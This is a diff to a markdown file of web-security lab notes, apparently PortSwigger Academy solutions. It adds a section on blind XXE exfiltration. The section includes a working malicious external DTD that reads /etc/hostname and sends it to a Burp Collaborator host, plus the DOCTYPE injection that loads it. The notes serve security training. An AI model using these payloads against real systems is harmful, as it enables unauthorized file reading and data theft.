@@ -243,6 +243,27 @@ Injected into the stock-check XML to load the DTD:
 
 ---
 
+### Exploiting blind XXE to exfiltrate data using a malicious external DTD
+
+**Methodology:** Host an external DTD that reads a file into a parameter entity and sends it to Burp Collaborator as a query-string of an HTTP request. Load the DTD from the vulnerable XML; the file contents arrive in the Collaborator interaction.
+
+**Payload(s):**
+
+Malicious DTD hosted on exploit server:
+```
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://BURP-COLLABORATOR-SUBDOMAIN/?x=%file;'>">
+%eval;
+%exfil;
+```
+
+Injected into the stock-check XML to load the DTD:
+```
+<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "YOUR-DTD-URL"> %xxe;]>
+```
+
+---
+
 ## File upload vulnerabilities
 
 ### Remote code execution via polyglot web shell upload
